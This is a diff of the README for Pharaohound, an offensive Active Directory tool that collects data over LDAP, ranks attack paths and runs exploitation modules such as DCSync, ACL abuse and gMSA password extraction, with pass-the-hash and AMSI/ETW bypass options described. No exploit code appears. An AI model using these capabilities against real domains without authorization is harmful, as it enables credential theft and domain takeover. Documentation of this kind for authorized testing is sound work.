@@ -1,608 +1,243 @@
-# ☥ Pharaohound ☥
-> **The Active Directory Collection, Analysis & Exploitation Framework**
+<div align="center">
 
-[![Python Version](https://img.shields.io/badge/python-3.8+-blue.svg)](https://www.python.org)
-[![Version](https://img.shields.io/badge/version-2.0.5-gold.svg)](https://github.com/Asbawy/pharaohound)
-[![Category: Active Directory](https://img.shields.io/badge/Focus-Active%20Directory%20%26%20Azure-teal.svg)](https://github.com/)
-[![License: MIT](https://img.shields.io/badge/License-MIT-green.svg)](LICENSE)
+# ☥ Pharaohound
 
-**Pharaohound** is a complete Active Directory security framework that **collects, analyzes, and maps attack paths** — all from a single interactive shell. It connects directly to AD via LDAP to enumerate objects (like BloodHound-python or SharpHound), runs 30+ automated security analyzers, scores OpSec risks, and compiles **copy-paste-ready exploitation playbooks** for penetration testers, CTF players, and red team operators.
+**Active Directory collection, analysis, and attack-path mapping — from a single CLI.**
 
-### What's New in v2.0
- 
- - **🔌 Built-in LDAP Collector** — Collect AD data directly from Domain Controllers via LDAP (NTLM/Kerberos auth), saving BloodHound-compatible JSON files or ZIP archives.
- - **🐚 Framework Interactive Shell** — A full framework interface with stateful variables, tab completion, command history, and a seamless collect → load → analyze → explore workflow.
- - **📡 `collect` CLI Subcommand** — One-liner collection: `pharaohound collect -t DC_IP -u user -p pass -d DOMAIN`.
- - **☁ AD CS + Azure + Hybrid** — 30+ analyzers covering ESC1–ESC13, Azure/Entra ID, SCCM, WSUS, Exchange, and more.
- - **⚔ Auto-Exploitation Engine** — 14 targeted Active Directory exploit modules runnable directly from the framework shell. Covers every major BloodHound edge: `DCSync`, `GenericAll`, `GenericWrite`, `WriteOwner`, `WriteDacl`, `Owns`, `ForceChangePassword`, `AddMembers`, `AddSelf`, `MemberOf`, `AllExtendedRights`, `ReadGMSAPassword`, `GetChanges`, and `Contains`.
+[![Python](https://img.shields.io/badge/python-3.8+-3776AB.svg?logo=python&logoColor=white)](https://www.python.org)
+[![Version](https://img.shields.io/badge/version-2.0.5-gold.svg)](https://github.com/Asbawy/pharaohound/releases)
+[![License](https://img.shields.io/badge/license-MIT-green.svg)](LICENSE)
+[![Focus](https://img.shields.io/badge/focus-Active%20Directory%20%26%20Entra%20ID-teal.svg)](#)
 
----
+</div>
 
-## ⚔ Pharaohound vs. BloodHound: The Hybrid Strategy
+Pharaohound is a lightweight, CLI-first framework for Active Directory security assessments. It
+collects AD data directly over LDAP, runs 30+ automated analyzers, maps the findings into ranked
+attack paths, and produces copy‑paste remediation and exploitation playbooks — without Neo4j, a
+GUI, or a separate collector. It is built for penetration testers, red teamers, and CTF players who
+need fast, actionable triage.
 
-### Why use Pharaohound instead of (or before) BloodHound?
-
-In fast-paced environments like **Capture The Flag (CTF) competitions** (e.g., HackTheBox, Pro Labs, OSCP) or time-boxed pentests, setting up the standard BloodHound GUI can be a bottleneck. Pharaohound solves this by offering a lightweight, CLI-first companion:
-
-1. **Collect & Analyze Without BloodHound**: Pharaohound has its own LDAP-based data collector — no need for SharpHound, BloodHound-python, or the Neo4j database. Connect to a DC, collect, and analyze in one command.
-2. **Eliminate Neo4j & GUI Overhead**: Starting Neo4j, logging in, uploading huge ZIP files, and waiting for graph rendering takes time. On low-resource attack VMs (like a 4GB Kali VM), Neo4j often causes OOM crashes. Pharaohound streams raw JSON files with **parallel ingestion workers**, finishing in milliseconds.
-3. **Instant Actionable Commands (No Search Required)**: BloodHound shows relationship paths but doesn't give you the commands. Pharaohound generates the exact commands (using `Impacket`, `Certipy`, `Coercer`, `PowerView`, etc.) to execute the attack.
-4. **Framework-Level Workflow**: Set variables once (`set target 10.10.10.10`), then every command in every playbook is automatically interpolated — 100% copy-paste-ready.
-5. **Designed for AD Beginners**: Pharaohound's `--noob` mode strips away intermediate graph hops, explains edge meanings in plain English, and outlines the step-by-step path to Domain Admin.
-
-> [!IMPORTANT]
-> **Pharaohound does NOT replace BloodHound.** It is your first-response triage tool.
-> Use Pharaohound to immediately identify high-signal paths and exploit low-hanging fruit. If you hit a wall or need complex multi-hop graph queries, import the collected data into the BloodHound GUI.
-
-### Comparison Table
-
-| Feature / Scenario | BloodHound (Neo4j GUI) | Pharaohound (Framework) |
-| :--- | :--- | :--- |
-| **Data Collection** | ❌ Requires separate tools (SharpHound, BH-python) | **🔌 Built-in LDAP collector** |
-| **Startup Overhead** | ❌ Minutes (Java Neo4j + Electron GUI) | **⚡ Milliseconds** (CLI framework) |
-| **System Resources** | ❌ Gigabytes of RAM (Java VM crashes) | **🟢 Negligible** (Iterative stream parser) |
-| **Exploitation Focus** | Relationship visualization | **Actionable commands & playbooks** |
-| **Framework Shell** | ❌ No interactive workflow | **🐚 Full collect→analyze→explore shell** |
-| **CTF & Quick Triage** | ❌ Slow import & laggy traversal | **⚡ Instant command line answers** |
-| **Beginner Friendly** | ❌ Complex nested relationships | **🐣 `--noob` mode** (ELI5 plain-English) |
-| **Evasion & Playbooks** | None (Static help text) | **⚙ `--vars` interpolation & `--evasion` payloads** |
-| **Multi-Hop Graph** | **🟢 Full interactive visual search** | ❌ Vis.js HTML export (simpler scope) |
+> [!WARNING]
+> **Authorized use only.** Pharaohound is an offensive security tool that enumerates and can modify
+> Active Directory objects. Use it exclusively against systems you own or are explicitly authorized
+> to test in writing. You are solely responsible for complying with all applicable laws and the
+> terms of your engagement. See [Responsible Use](#responsible-use).
 
 ---
 
-## 📸 Console Screenshots & Output Examples
+## Contents
 
-Here is how Pharaohound visualizes Active Directory vulnerabilities, maps out detailed step-by-step exploitation playbooks, and generates prioritized recommendations directly in your terminal:
-
-### 1. Prioritized Recommendations & Command Blueprints
-Pharaohound analyzes the domain and provides a prioritized remediation and exploitation blueprint, listing exact commands, alternative methods, detection footprints, and defender fixes:
-![Prioritized Recommendations and Commands Output](imgs/loggingHTB3.png)
-
-### 2. High-Fidelity Attack Paths
-Instead of forcing you to guess how to exploit relationships, Pharaohound spells out the exact exploitation steps and commands needed to reach your target:
-![Attack Path Playbook Example - MAQ to RBCD](imgs/loggingHTB2.png)
-
-### 3. Detailed Vulnerability Analyses
-For every discovered vulnerability type, Pharaohound generates deep, ELI5 (Explain Like I'm 5) explanations, risk analyses, and defender actions:
-![Vulnerability & Finding Analysis Example - Shadow Credentials](imgs/loggingHTB.png)
-
----
-
-## ⚱ Key Features
-
-### 🔌 Data Collection
-*   **Built-in LDAP Collector**: Connect directly to Domain Controllers via LDAP to enumerate users, groups, computers, domains, GPOs, OUs, containers, Certificate Authorities, and Certificate Templates.
-*   **Authentication Methods**: NTLM (`DOMAIN\user` + password), Kerberos (ccache/TGT), and Simple bind.
-*   **Smart Auth Fallback**: Automatically attempts Kerberos authentication (obtaining a TGT via `impacket` and performing SASL/GSSAPI bind using the resolved DC hostname) if NTLM authentication fails or is disabled.
-*   **BloodHound-Compatible Output**: Saves collected data as standard SharpHound JSON files or ZIP archives — importable by both Pharaohound and the BloodHound GUI.
-*   **Collection Methods**: `All`, `Default`, `DCOnly`, `ObjectProps`, `Trusts`, `Container`, `CertServices`, `ACL`.
-*   **Custom DNS**: Specify a custom DNS server with `--dns-server` for environments without default DNS resolution.
-
-### 🐚 Framework Interactive Shell
-*   **Full Workflow**: `collect` → `load` → `analyze` → `paths` / `recs` / `export` — all from a single interactive prompt.
-*   **Tab Completion**: Auto-complete commands, node names, edge types, and variable keys.
-*   **Command History**: Navigate previous commands with readline support.
-*   **Stateful Variables**: Set once with `set target 10.10.10.10`, used everywhere — in collection, analysis, and all playbook commands.
-*   **Dynamic Prompt**: Shows domain name and analysis status (e.g., `☥ pharaohound(CORP.LOCAL) ✓>`).
-
-### ⚡ Analysis Engine
-*   **Streaming JSON Parser**: Uses `ijson` to parse multi-gigabyte collections iteratively with flat memory usage. Falls back to a custom chunked reader if dependencies are missing.
-*   **Parallel Threading Ingestion**: Ingests all object types in parallel using a `ThreadPoolExecutor`.
-*   **30+ Security Analyzers**: Covers Kerberos attacks, delegation abuse, AD CS ESC1–ESC13, Azure/Entra ID, SCCM, WSUS, Exchange, honeytokens, and more.
-*   **OpSec-Aware Path Scoring**: Attack paths ranked by detection probability using Event ID footprint analysis.
-
-### ⚙ Tactical Operations
-*   **Variable Interpolation (`--vars`)**: Substitutes command placeholders (`<DC_IP>`, `<PASSWORD>`, `<TARGET_USER>`) dynamically using an environment JSON file.
-*   **Tactical Evasion Engine (`--evasion`)**: Prepends AMSI and ETW bypass payloads to PowerShell playbooks.
-*   **"Pentest Noob" Mode (`--noob`)**: Translates complex AD relationships into step-by-step English instructions.
-*   **Multi-Format Reporting**: Console, interactive HTML graph (Vis.js), and detailed text summaries.
-*   **GitHub Update Notifier**: Non-blocking version check on startup.
+- [Why Pharaohound](#why-pharaohound)
+- [Features](#features)
+- [Installation](#installation)
+- [Quick start](#quick-start)
+- [Usage](#usage)
+  - [Interactive shell](#interactive-shell)
+  - [Command-line flags](#command-line-flags)
+  - [Data collection](#data-collection)
+- [Exploring the directory](#exploring-the-directory)
+- [Analyzers](#analyzers)
+- [Exploitation modules](#exploitation-modules)
+- [Playbook variables & evasion](#playbook-variables--evasion)
+- [Reporting](#reporting)
+- [Compatibility](#compatibility)
+- [Dependencies](#dependencies)
+- [Project layout](#project-layout)
+- [Responsible use](#responsible-use)
+- [Contributing](#contributing)
+- [License](#license)
 
 ---
 
-## 📁 Repository Structure
+## Why Pharaohound
 
-```text
-├── pharaohound/                     # Main Python package
-│   ├── __init__.py                  # v2.0.5 version and package info
-│   ├── __main__.py                  # Entry point for 'python -m pharaohound'
-│   ├── cli.py                       # CLI parsing, subcommands, and engine coordinator
-│   ├── shell.py                     # ★ Framework interactive shell (primary interface)
-│   ├── attack_paths.py              # Attack path building logic and OpSec scoring
-│   ├── graph.py                     # Graph traversal helper utilities
-│   ├── intelligence.py              # Remediation and playbooks database
-│   ├── models.py                    # BloodHound AD/Azure entity models
-│   ├── noob.py                      # "Pentest Noob" mode translator
-│   ├── parsers.py                   # Parallel ijson/chunked loader
-│   ├── reachability.py              # Compromised user reachability analysis
-│   ├── recommendations.py           # OpSec-Aware prioritizing engine
-│   ├── tactical.py                  # Playbook variable interpolation + evasion
-│   ├── theme.py                     # Color themes, glyphs, and banner
-│   ├── update.py                    # Non-blocking GitHub update notifier
-│   │
-│   ├── collector/                   # ★ NEW — LDAP data collection engine
-│   │   ├── __init__.py              # Package exports (ADCollector, LDAPClient)
-│   │   ├── ldap_client.py           # LDAP connection (NTLM/Kerberos/Simple)
-│   │   ├── enumerators.py           # Per-type LDAP query classes (9 enumerators)
-│   │   ├── resolver.py              # SID/DNS resolution cache + well-known SIDs
-│   │   ├── output.py                # BloodHound-compatible JSON/ZIP writer
-│   │   └── collector.py             # Main collection orchestrator
-│   │
-│   ├── analyzers/                   # Modular finding analyzers (30+ modules)
-│   │   ├── __init__.py              # Dynamic analyzer imports list
-│   │   ├── base.py                  # BaseAnalyzer and Finding structures
-│   │   ├── registry.py              # Self-registering analyzer loader
-│   │   ├── kerberoast.py            # Kerberoasting analyzer
-│   │   ├── asrep.py                 # ASREP-roasting analyzer
-│   │   ├── adcs.py                  # AD CS ESC1-ESC13 analyzer
-│   │   ├── azure.py                 # Azure/Hybrid AD paths analyzer
-│   │   ├── azure_advanced.py        # PRT extraction, Intune, Seamless SSO
-│   │   ├── infrastructure.py        # SCCM, WSUS, Exchange abuse
-│   │   ├── honeytoken.py            # Honeytoken/deception detection
-│   │   ├── ticket_forging.py        # Golden/Silver ticket capabilities
-│   │   └── ...                      # 20+ additional vulnerability analyzers
-│   │
-│   ├── modules/                     # ★ Auto-exploitation engine (14 modules)
-│   │   ├── __init__.py              # Package exports (ModuleRegistry, ExploitModule)
-│   │   ├── base.py                  # ExploitModule ABC, ExploitOutput, ModuleOption
-│   │   ├── registry.py              # Dynamic module discovery via pkgutil
-│   │   ├── dcsync.py                # DCSync — credential dump via AD replication
-│   │   ├── generic_all.py           # GenericAll — multi-technique dispatcher
-│   │   ├── generic_write.py         # GenericWrite — SPN hijack, RBCD, script path, etc.
-│   │   ├── write_owner.py           # WriteOwner — ownership takeover + DACL mod
-│   │   ├── write_dacl.py            # WriteDacl — arbitrary ACE injection
-│   │   ├── owns.py                  # Owns — owner-privilege DACL manipulation
-│   │   ├── force_change_password.py # ForceChangePassword — LDAP/SAMR password reset
-│   │   ├── add_members.py           # AddMembers — group member injection
-│   │   ├── add_self.py              # AddSelf — self-membership escalation
-│   │   ├── member_of.py             # MemberOf — group membership analysis/exploit
-│   │   ├── all_extended_rights.py   # AllExtendedRights — auto-detect & exploit
-│   │   ├── read_gmsa_password.py    # ReadGMSAPassword — gMSA NT hash extraction
-│   │   ├── get_changes.py           # GetChanges — targeted AD replication
-│   │   └── contains.py              # Contains — OU/container object manipulation
-│   │
-│   └── reporters/                   # Output formatters
-│       ├── __init__.py              # Reporters init
-│       ├── console.py               # Rich/ASCII console outputs
-│       ├── text.py                  # Text file reporter
-│       └── html.py                  # Interactive HTML graph reporter (Vis.js)
-│
-├── pharaohound.py                   # Root script launcher wrapper
-├── pyproject.toml                   # PEP 517 build config (v2.0.5)
-├── requirements.txt                 # Runtime dependencies
-└── vars.json                        # Example variables config
-```
+Pharaohound is designed as a **first-response triage tool** that complements — not replaces —
+BloodHound. In time-boxed pentests and CTFs, standing up Neo4j and the BloodHound GUI, uploading
+archives, and waiting for graph rendering is slow and resource-heavy. Pharaohound streams raw JSON
+with parallel ingestion, surfaces high-signal paths immediately, and hands you the exact commands
+to exploit them.
+
+| | BloodHound (Neo4j + GUI) | Pharaohound |
+|---|---|---|
+| Data collection | Separate tools (SharpHound, bloodhound-python) | Built-in LDAP collector |
+| Startup | Java/Neo4j + Electron GUI | CLI, near-instant |
+| Memory footprint | GBs of RAM | Flat (streaming parser) |
+| Output | Relationship visualization | Ranked paths **plus** copy‑paste commands |
+| Workflow | Manual, GUI-driven | Scripted `collect → analyze → explore` shell |
+| Multi-hop graph queries | Full interactive graph | Simpler Vis.js HTML export |
+
+For complex, multi-hop graph queries, export your data and continue in the BloodHound GUI.
 
 ---
 
-## 🚀 Installation & Setup
+## Features
 
-### Install via pipx (Recommended)
-The recommended way to install `pharaohound` as a standalone CLI tool:
+**Data collection**
+- Built-in LDAP collector for users, groups, computers, domains, GPOs, OUs, containers, and AD CS
+  objects.
+- Authentication via NTLM, Kerberos (ccache/TGT), pass-the-hash, or simple bind, with an automatic
+  NTLM→Kerberos fallback.
+- Output as SharpHound-style JSON (individual files or a ZIP archive).
+
+**Analysis engine**
+- Streaming JSON ingestion with `ijson` (flat memory on multi-gigabyte collections) and a parallel
+  loader; falls back to a pure-Python reader when `ijson` is unavailable.
+- 30+ analyzers spanning Kerberos attacks, delegation, AD CS (ESC1–ESC13), Azure/Entra ID, GPO and
+  ACL abuse, trusts, and hygiene checks.
+- OpSec-aware path scoring that ranks attack paths by their likely detection footprint (Event IDs).
+
+**Workflow & tooling**
+- Interactive framework shell with stateful variables, tab completion, and command history.
+- Reachability analysis that filters findings and paths to what is exploitable from a given
+  foothold.
+- Variable interpolation (`--vars`) and an optional evasion mode (`--evasion`) for playbook commands.
+- "Noob" mode (`--noob`) that translates findings into plain-English, step-by-step guidance.
+- Console, text, and interactive HTML (Vis.js) reports.
+
+---
+
+## Installation
+
+Requires Python 3.8 or newer.
 
 ```bash
+# Recommended: isolated CLI install
 pipx install .
-```
 
-### Standard pip Installation
-```bash
+# Or a standard pip install
 pip install .
-```
 
-### Install with Collection Support
-The collector requires `ldap3` for LDAP communication. It's included in the default dependencies, but you can install it explicitly:
-```bash
-pip install ldap3 dnspython
-```
-
-### Local Script Execution
-Run directly from the repository without installing:
-```bash
+# Or run from the repository without installing
 python pharaohound.py <directory_with_bloodhound_jsons>
 ```
 
-Once installed, execute the tool from anywhere:
+Core dependencies (`ijson`, `rich`, `ldap3`, `dnspython`, `impacket`) are declared in
+`pyproject.toml` and installed automatically. `ldap3` is required for data collection; `impacket`
+is used for the Kerberos authentication fallback.
+
+After installation, the `pharaohound` command is available on your `PATH`:
+
 ```bash
-# Launch interactive framework shell
-pharaohound
-
-# Analyze existing BloodHound data
-pharaohound <directory_with_bloodhound_jsons>
-
-# Or via module
-python -m pharaohound
+pharaohound            # interactive shell
+pharaohound <dir>      # analyze an existing collection
+python -m pharaohound  # equivalent module invocation
 ```
 
 ---
 
-## 🛠 Usage & Command Line Options
+## Quick start
 
-### Three Entry Modes
-
-#### 1. Interactive Framework Shell (Recommended)
 ```bash
+# 1. Collect AD data over LDAP and analyze it in one step
+pharaohound collect -t 10.10.10.10 -u jsmith -p 'P@ssw0rd!' -d CORP.LOCAL --analyze
+
+# 2. Or analyze an existing SharpHound/BloodHound collection
+pharaohound ./loot/bloodhound_data/ --all --output ./reports/
+
+# 3. Or drive everything from the interactive shell
 pharaohound
 ```
-Launches the full framework interface — collect, analyze, and explore from a single interactive prompt.
 
-#### 2. CLI Data Collection
-```bash
-pharaohound collect -t <DC_IP> -u <USERNAME> -p <PASSWORD> -d <DOMAIN>
-```
-One-liner AD data collection — connects to a Domain Controller, enumerates all AD objects, and saves BloodHound-compatible JSON files.
+---
 
-#### 3. Direct Analysis (Legacy Mode)
-```bash
-pharaohound <directory_with_bloodhound_jsons> --all
-```
-Classic mode — parse existing BloodHound JSON files and run all analyzers.
+## Usage
 
-### Main CLI Flags
+Pharaohound has three entry points:
+
+| Mode | Command | Purpose |
+|---|---|---|
+| Interactive shell | `pharaohound` | Full `collect → load → analyze → explore` workflow |
+| Data collection | `pharaohound collect -t … -u … -p … -d …` | One-shot LDAP collection to JSON |
+| Direct analysis | `pharaohound <dir> --all` | Parse an existing collection and run all analyzers |
+
+### Interactive shell
+
+Launch with `pharaohound` (no arguments). Available commands:
+
+| Command | Category | Description |
+|---|---|---|
+| `collect` | Collection | Start AD data collection (interactive prompts or inline args) |
+| `load <dir>` | Loading | Load BloodHound JSON files from a directory or ZIP |
+| `analyze` | Analysis | Run all analyzers on the loaded data |
+| `set <key> <value>` | Variables | Set a framework variable (e.g. `set target 10.10.10.10`) |
+| `unset <key>` | Variables | Remove a framework variable |
+| `options` | Variables | Show all current variable settings |
+| `nodes [type]` | Exploration | List loaded AD objects, optionally filtered by type |
+| `find <name>` | Exploration | Search for a node by partial, case-insensitive name |
+| `info <name>` | Exploration | Show a node's properties, flags, and ACEs |
+| `stats` | Exploration | Show domain statistics |
+| `paths` | Attack | List discovered attack paths with OpSec ratings |
+| `path <n>` | Attack | Show the detailed steps for one attack path |
+| `recs` | Attack | Show prioritized recommendations with commands |
+| `commands <edge>` | Attack | Show exploitation playbooks for a BloodHound edge |
+| `edges` | Attack | List known edge types with intelligence entries |
+| `modules` | Exploitation | List available auto-exploitation modules |
+| `exploit <module>` | Exploitation | Run an exploitation module against a target |
+| `compromised [sub]` | Reachability | Manage footholds (`add`, `remove`, `list`, `clear`) |
+| `export <fmt> [path]` | Reporting | Export a report (`text`, `html`, or `both`) |
+| `save` / `restore` / `sessions` | Session | Save, restore, and list session state |
+| `status` / `banner` / `clear` / `history` | Utility | Framework status and shell utilities |
+| `help` | Utility | Show all commands |
+| `exit` / `quit` | Utility | Exit the framework |
+
+### Command-line flags
+
+**Analysis**
 
 | Flag | Description |
 |---|---|
-| `directory` | Folder containing SharpHound or BloodHound `.json` collections |
-| `-o`, `--output` | Target directory for reports (default: `.`) |
+| `directory` | Folder (or ZIP) containing SharpHound/BloodHound `.json` collections |
+| `-o`, `--output` | Output directory for reports (default: `.`) |
 | `--format` | Report format: `text`, `html`, `both`, `console-only` (default: `both`) |
-| `--user` | Compromised user (`USER@DOMAIN`). Can be repeated. |
+| `--user` | Compromised user (`USER@DOMAIN`); may be repeated |
 | `--all` | Full unfiltered scan (skip user selection) |
-| `--no-color` | Disable ANSI colors |
-| `--no-rich` | Disable Rich tables (ASCII fallback) |
-| `--workers` | Parallel worker count for ingestion |
-| `--list-analyzers` | List all registered analyzers and exit |
-| `--noob` | Simplified jargon-free output |
-| `--evasion` | Prepend AMSI/ETW bypass payloads |
-| `--vars` | JSON config file for variable interpolation |
+| `--workers` | Parallel ingestion worker count |
+| `--list-analyzers` / `--list-modules` | List analyzers / modules and exit |
+| `--noob` | Simplified, jargon-free output |
+| `--evasion` | Prepend AMSI/ETW bypass payloads to PowerShell playbooks |
+| `--vars <file>` | JSON file for playbook variable interpolation |
 | `--shell` | Drop into the interactive shell after analysis |
+| `--no-color` / `--no-rich` | Disable ANSI colors / Rich tables |
 
-### Collection Subcommand Flags
-
-```bash
-pharaohound collect --help
-```
+**Collection** (`pharaohound collect`)
 
 | Flag | Description |
 |---|---|
 | `-t`, `--target` | Target Domain Controller IP or hostname (required) |
 | `-u`, `--user` | Username for authentication (required) |
-| `-p`, `--pass` | Password for authentication (required) |
-| `-d`, `--domain` | Domain name, e.g., `CORP.LOCAL` (required) |
+| `-p`, `--pass` | Password for authentication |
+| `-H`, `--hash` | NTLM hash for pass-the-hash (`LM:NT` or bare NT) |
+| `-d`, `--domain` | Domain name, e.g. `CORP.LOCAL` (required) |
 | `--auth` | Auth method: `ntlm` (default), `simple`, `kerberos` |
 | `--dns-server` | Custom DNS server IP |
 | `-o`, `--output` | Output directory (default: `.`) |
-| `--method` | Collection method: `All`, `Default`, `DCOnly`, `ObjectProps`, `Trusts`, `Container`, `CertServices`, `ACL` |
-| `--no-zip` | Save individual JSON files instead of a ZIP archive |
+| `--method` | `All`, `Default`, `DCOnly`, `ObjectProps`, `Trusts`, `Container`, `CertServices`, `ACL` |
+| `--no-zip` | Save individual JSON files instead of a ZIP |
 | `--secure` | Use LDAPS (SSL/TLS) |
-| `--analyze` | Automatically analyze after collection completes |
+| `--analyze` | Analyze automatically after collection |
 
----
-
-## 🐚 Framework Interactive Shell
-
-The interactive shell is the primary way to use Pharaohound. Launch it with `pharaohound` (no arguments).
-
-### Full Command Reference
-
-| Command | Category | Description |
-|---|---|---|
-| `collect` | Collection | Start AD data collection (interactive prompts or inline args) |
-| `load <dir>` | Loading | Load BloodHound JSON files from a directory |
-| `analyze` | Analysis | Run all 30+ security analyzers on loaded data |
-| `set <key> <value>` | Variables | Set a framework variable (e.g., `set target 10.10.10.10`) |
-| `unset <key>` | Variables | Remove a framework variable |
-| `options` | Variables | Show all current variable settings |
-| `nodes [type]` | Exploration | List loaded AD objects (filter: `user`, `group`, `computer`, `gpo`, `ou`, `domain`, `ca`, `certtemplate`, `azure`) |
-| `find <name>` | Exploration | Search for a node by partial name match |
-| `info <name>` | Exploration | Show detailed node properties, ACEs, and flags |
-| `stats` | Exploration | Show domain statistics |
-| `paths` | Attack | List all discovered attack paths with OpSec ratings |
-| `path <n>` | Attack | Show detailed steps for a specific attack path |
-| `recs` | Attack | Show prioritized recommendations with commands |
-| `commands <edge>` | Attack | Show exploitation playbooks for a BloodHound edge (e.g., `GenericAll`) |
-| `edges` | Attack | List all known edge types with intelligence |
-| `modules` | Exploitation | List all available auto-exploitation modules |
-| `exploit <module>` | Exploitation | Run an auto-exploitation module against a target |
-| `compromised [subcmd]`| Reachability | Manage compromised accounts and filter findings/paths (`add`, `remove`, `list`, `clear`) |
-| `export <fmt> [path]` | Reporting | Export report (`text`, `html`, or `both`) |
-| `status` | Utility | Show framework status (loaded data, analysis state) |
-| `banner` | Utility | Show the Pharaohound banner |
-| `clear` | Utility | Clear the terminal screen |
-| `history` | Utility | Show command history |
-| `help` | Utility | Show all available commands |
-| `exit` / `quit` | Utility | Exit the framework |
-
----
-
-## 🔍 Active Directory Exploration Guide
-
-Once your data is loaded in the interactive shell, you can search, list, and query the properties of any AD object. This allows you to explore the environment without needing the BloodHound GUI.
-
-### 1. Listing Objects (`nodes`)
-Use the `nodes` command to list objects in the directory. You can optionally filter by type: `user`, `group`, `computer`, `gpo`, `ou`, `domain`, `ca`, `certtemplate`, or `azure`.
-
-**Example: Listing Groups**
-```text
-☥ pharaohound (SUPPORT.HTB) ✓> nodes group
-
-  Objects (49):
-      1. [group] Access Control Assistance Operators@SUPPORT.HTB
-      2. [group] Account Operators@SUPPORT.HTB (ADMIN, HIGH-VALUE)
-      3. [group] Administrators@SUPPORT.HTB (ADMIN, HIGH-VALUE)
-      4. [group] Allowed RODC Password Replication Group@SUPPORT.HTB
-      5. [group] Backup Operators@SUPPORT.HTB (ADMIN, HIGH-VALUE)
-      6. [group] Cert Publishers@SUPPORT.HTB (HIGH-VALUE)
-      7. [group] Certificate Service DCOM Access@SUPPORT.HTB
-      8. [group] Cloneable Domain Controllers@SUPPORT.HTB
-      9. [group] Cryptographic Operators@SUPPORT.HTB (HIGH-VALUE)
-      10. [group] Denied RODC Password Replication Group@SUPPORT.HTB
-      ...
-```
-
-**Example: Listing Users**
-```text
-☥ pharaohound (SUPPORT.HTB) ✓> nodes user
-
-  Objects (20):
-      1. [user] Administrator@SUPPORT.HTB (ADMIN)
-      2. [user] Guest@SUPPORT.HTB
-      3. [user] anderson.damian@SUPPORT.HTB
-      4. [user] bardot.mary@SUPPORT.HTB
-      5. [user] cromwell.gerard@SUPPORT.HTB
-      6. [user] daughtler.mabel@SUPPORT.HTB
-      7. [user] ford.victoria@SUPPORT.HTB
-      8. [user] hernandez.stanley@SUPPORT.HTB
-      9. [user] krbtgt@SUPPORT.HTB (ADMIN, SPN)
-      10. [user] langley.lucy@SUPPORT.HTB
-      11. [user] ldap@SUPPORT.HTB
-      ...
-```
-
-### 2. Searching for Objects (`find`)
-Use the `find` command to search for any object by a partial, case-insensitive name match.
-
-**Example: Finding Administrators**
-```text
-☥ pharaohound (SUPPORT.HTB) ✓> find admin
-  Matches:
-    - [user] Administrator@SUPPORT.HTB (ADMIN)
-    - [group] Administrators@SUPPORT.HTB (ADMIN, HIGH-VALUE)
-    - [group] Domain Admins@SUPPORT.HTB (ADMIN, HIGH-VALUE)
-    - [group] Enterprise Admins@SUPPORT.HTB (ADMIN, HIGH-VALUE)
-    - [group] Schema Admins@SUPPORT.HTB (ADMIN, HIGH-VALUE)
-```
-
-### 3. Reviewing Object Details (`info`)
-Use the `info` command to dump a node's active properties, nested group memberships, and its Active Directory Access Control Entries (ACEs).
-
-**Example: Inspecting a Computer Account**
-```text
-☥ pharaohound (SUPPORT.HTB) ✓> info SUPPORT-DC.SUPPORT.HTB
-  Name: SUPPORT-DC.SUPPORT.HTB
-  Type: COMPUTER
-  SID: S-1-5-21-1677581083-3380853377-188903654-1001
-  DN: CN=SUPPORT-DC,OU=Domain Controllers,DC=support,DC=htb
-  OS: Windows Server 2019 Standard
-  Enabled: True
-  
-  [☥] Direct Inbound ACEs (12):
-    - SHARED SUPPORT ACCOUNTS@SUPPORT.HTB holds GenericAll
-    - ENTERPRISE ADMINS@SUPPORT.HTB holds GenericAll
-    - DOMAIN ADMINS@SUPPORT.HTB holds GenericAll
-    ...
-```
-
-### 4. Smart Reachability Analysis (`compromised`)
-When you establish a foothold in a domain, you can tell the framework which user, group, or computer you have compromised. Pharaohound will calculate the transitive reachability closure of that account and filter all security findings and attack paths to only display what is **actually reachable and exploitable** from your current position.
-
-* **List compromised footholds**:
-  ```text
-  ☥ pharaohound (SUPPORT.HTB)> compromised
-  ```
-* **Add a compromised account/SID**:
-  ```text
-  ☥ pharaohound (SUPPORT.HTB)> compromised add support
-  [✓] Marked support as compromised.
-  Note: Run analyze to recalculate reachable paths.
-  ```
-* **Remove a compromised account**:
-  ```text
-  ☥ pharaohound (SUPPORT.HTB)> compromised remove support
-  ```
-* **Clear all footholds**:
-  ```text
-  ☥ pharaohound (SUPPORT.HTB)> compromised clear
-  ```
-
-Once added, running **`analyze`** will output:
-```text
-☥ pharaohound (SUPPORT.HTB) ✓> analyze
-
-[☥] Running analyzers…
-  [☥] Reachability Analysis active. Filtering to compromised foothold...
-  
-  [✓] Analysis complete: 3 findings, 1 attack paths, 2 recommendations
-```
-
-### 5. Session Save & Restore (`save` / `restore`)
-If you need to pause your assessment or share your state, you can save your entire interactive session. This serializes all global variables, compromised footholds, findings, attack paths, and recommendations. 
-
-Sessions are saved under `~/.pharaohound/sessions/` (or `.sessions/` on Linux/macOS) and can be restored instantly, automatically reloading database archives in the background.
-
-* **Save the current session**:
-  ```text
-  ☥ pharaohound (SUPPORT.HTB) ✓> save my_foothold_session
-  
-    [☥] Packing and sealing session state...
-    [✓] SESSION SAVED SUCCESSFUL
-      Name: my_foothold_session
-      Path: ~/.pharaohound/sessions/my_foothold_session.json
-  ```
-* **List all saved sessions**:
-  ```text
-  ☥ pharaohound (SUPPORT.HTB) ✓> sessions
-  
-    Saved Pharaohound Sessions:
-      1. my_foothold_session                (SUPPORT.HTB)             Saved: 2026-06-30 10:55:00  [vars=4, footholds=1]
-  ```
-* **Restore a saved session**:
-  ```text
-  ☥ pharaohound> restore my_foothold_session
-  
-    [☥] Opening tomb and restoring session state...
-    [✓] Reconstructing memory graph...
-    [⚱] Reloading AD objects from source: ./20260630071839_support_htb_pharaohound.zip
-      Streaming 6 JSON file(s) with 6 parallel workers…
-      Ingestion complete. Beginning ritual of analysis…
-  
-  ============================================================
-    [✓] SESSION RESTORED SUCCESSFULLY
-  ============================================================
-    Domain:          SUPPORT.HTB
-    Objects:         191 loaded
-    Findings:        3 restored
-    Attack Paths:    1 restored
-    Compromised:     1 foothold(s) active
-  ============================================================
-  ```
-
----
-
-### Example Session: Collect → Analyze → Explore
-
-```text
-$ pharaohound
-
-   ☥  PHARAOHOUND FRAMEWORK — Interactive Mode
-
-  Quick Start:
-    1. collect              — Collect data from Active Directory via LDAP
-    2. load <dir>           — Load existing BloodHound JSON files
-    3. analyze              — Run all security analyzers
-    4. paths / recs         — Explore attack paths & recommendations
-    5. export html          — Generate HTML report
-
-  ☥ pharaohound> set target 10.10.10.10
-  [✓] target → 10.10.10.10
-
